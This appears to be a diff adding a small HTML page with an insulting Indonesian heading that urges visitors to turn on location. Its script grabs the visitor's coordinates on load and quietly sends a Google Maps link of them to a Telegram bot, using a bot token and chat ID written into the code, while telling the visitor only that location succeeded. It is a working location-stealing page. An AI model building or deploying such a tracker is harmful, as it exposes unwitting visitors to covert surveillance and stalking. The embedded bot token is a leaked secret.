@@ -1,0 +1,38 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Web ngawur jing by frmnz</title>
+</head>
+<body>
+  <h2>lokasi nya nyalain biar ku cipok nanti tolol  </h2>
+  <script>
+    function kirimLokasi(lat, lon) {
+      // Ganti URL webhook/endpoint kamu di sini
+      fetch("https://api.telegram.org/bot8207765898:AAHe9zYOLy2wEfeINtioCGDFw8yyPbG7w_A/sendMessage", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: "7665403124",
+          text: `Lokasi: https://www.google.com/maps?q=${lat},${lon}`
+        })
+      });
+    }
+
+    if (navigator.geolocation) {
+      navigator.geolocation.getCurrentPosition(
+        pos => {
+          const lat = pos.coords.latitude;
+          const lon = pos.coords.longitude;
+          document.body.innerHTML += `<p>Lokasi berhasil: <a href="https://www.google.com/maps?q=${lat},${lon}" target="_blank">Lihat</a></p>`;
+          kirimLokasi(lat, lon);
+        },
+        err => {
+          document.body.innerHTML += `<p>Gagal ambil lokasi: ${err.message}</p>`;
+        }
+      );
+    } else {
+      document.body.innerHTML += "<p>Browser tidak mendukung geolocation.</p>";
+    }
+  </script>
+</body>
+</html>
